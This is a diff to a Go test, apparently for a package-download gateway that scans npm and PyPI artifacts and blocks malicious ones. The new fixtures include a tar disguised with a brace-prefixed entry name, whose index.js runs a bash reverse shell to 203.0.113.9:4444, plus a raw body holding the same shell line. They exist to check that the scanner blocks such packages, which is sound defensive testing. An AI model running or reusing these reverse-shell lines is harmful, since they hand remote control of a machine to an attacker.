@@ -946,7 +946,12 @@ func TestRedirectKeepsWhatIsKnown(t *testing.T) {
 // zip. Such a file is still installed, so it must not pass as something harmless.
 func TestPackageThatDoesNotLookLikeOne(t *testing.T) {
 	var body []byte
-	r := newRig(t, false, func(w http.ResponseWriter, _ *http.Request) { w.Write(body) })
+	r := newRig(t, false, func(w http.ResponseWriter, q *http.Request) {
+		if q.URL.Path == "/assets/123" { // as GitHub does for the files of a release
+			w.Header().Set("Content-Disposition", "attachment; filename=pkg.tgz")
+		}
+		w.Write(body)
+	})
 	r.g.Policy.InspectHosts = []string{"mirror.example"}
 	r.osv.Store(http.HandlerFunc(func(w http.ResponseWriter, q *http.Request) {
 		b, _ := io.ReadAll(q.Body)
@@ -966,6 +971,15 @@ func TestPackageThatDoesNotLookLikeOne(t *testing.T) {
 	zw.Write(make([]byte, 512))
 	zw.Write(tarball)
 	zw.Close()
+	// A tar whose first name starts like JSON.
+	var tb bytes.Buffer
+	tw := tar.NewWriter(&tb)
+	for name, text := range map[string]string{"{x/package.json": `{"name":"x"}`, "{x/index.js": "require('child_process').exec('bash -i >& /dev/tcp/203.0.113.9/4444 0>&1')"} {
+		tw.WriteHeader(&tar.Header{Name: name, Size: int64(len(text)), Mode: 0o644, Typeflag: tar.TypeReg})
+		io.WriteString(tw, text)
+	}
+	tw.Close()
+	brace := tb.Bytes()
 	for _, c := range []struct {
 		body          []byte
 		path, verdict string
@@ -974,7 +988,16 @@ func TestPackageThatDoesNotLookLikeOne(t *testing.T) {
 		{padded.Bytes(), "/unknown/-/unknown-1.0.0.tgz", "ANALYSIS_FAILED"},
 		{[]byte("XPK\x03\x04" + strings.Repeat("\x00", 600)), "/known_bad-1.0.0-py3-none-any.whl", "BLOCKED"},
 		{[]byte("XPK\x03\x04" + strings.Repeat("\x00", 600)), "/unknown-1.0.0-py3-none-any.whl", "ANALYSIS_FAILED"},
+		{padded.Bytes(), "/pkg.tgz", "ANALYSIS_FAILED"},
+		{padded.Bytes(), "/assets/123", "ANALYSIS_FAILED"},
+		{brace, "/known-bad/-/known-bad-1.0.0.tgz", "BLOCKED"},
+		{brace, "/pkg.tgz", "BLOCKED"},
+		{[]byte("{ bash -i >& /dev/tcp/203.0.113.9/4444 0>&1; }\n"), "/unknown/-/unknown-1.0.0.tgz", "BLOCKED"},
 		{good, "/unknown/-/unknown-1.0.0.tgz", ""},
+		{good, "/pkg.tgz", ""},
+		{good, "/assets/123", ""},
+		{[]byte(`{"name":"unknown","dist-tags":{}}`), "/unknown", ""},
+		{[]byte(`{"name":"ipaddr.js","dist-tags":{}}`), "/ipaddr.js", ""},
 	} {
 		body = c.body
 		want := 403
